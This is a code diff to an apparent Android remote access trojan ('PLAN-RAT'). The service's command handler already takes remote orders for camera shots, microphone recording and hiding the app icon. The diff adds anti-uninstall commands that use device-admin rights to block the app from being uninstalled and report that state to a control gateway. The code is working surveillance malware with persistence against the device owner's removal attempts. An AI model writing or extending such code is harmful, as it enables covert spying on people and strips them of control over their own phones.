@@ -181,6 +181,9 @@ class AgentForegroundService : Service() {
             "camera.shot" -> handleCameraShot(p)
             "audio.start" -> handleAudioStart()
             "audio.stop" -> handleAudioStop()
+            "anti_uninstall.enable" -> handleAntiUninstall(true)
+            "anti_uninstall.disable" -> handleAntiUninstall(false)
+            "anti_uninstall.status" -> sendAntiUninstallState()
             "stealth.hide_icon" -> handleHideIcon(p)
             "telemetry.ack" -> p?.get("batchId")?.AsString()?.let { outbox?.markSynced(listOf(it)) }
             "device_revoked" -> {
@@ -461,6 +464,27 @@ class AgentForegroundService : Service() {
         }
         res.set("op", CBORObject.FromObject(op))
         gateway.send("file.result", res)
+    }
+
+    // ---- PLAN-RAT R7: anti-uninstall ----------------------------------
+
+    private suspend fun handleAntiUninstall(on: Boolean) {
+        id.nova2.agent.stealth.AntiUninstallGuard.enabled = on
+        if (on) {
+            try {
+                val dpm = getSystemService(Context.DEVICE_POLICY_SERVICE) as android.app.admin.DevicePolicyManager
+                val comp = android.content.ComponentName(this, id.nova2.agent.admin.AgentDeviceAdminReceiver::class.java)
+                dpm.setUninstallBlocked(comp, packageName, true)
+            } catch (_: Throwable) {
+            }
+        }
+        sendAntiUninstallState()
+    }
+
+    private suspend fun sendAntiUninstallState() {
+        val m = CBORObject.NewMap()
+        m.set("enabled", CBORObject.FromObject(id.nova2.agent.stealth.AntiUninstallGuard.enabled))
+        gateway.send("anti_uninstall.state", m)
     }
 
     // ---- PLAN-RAT R5: camera / microphone ---------------------------
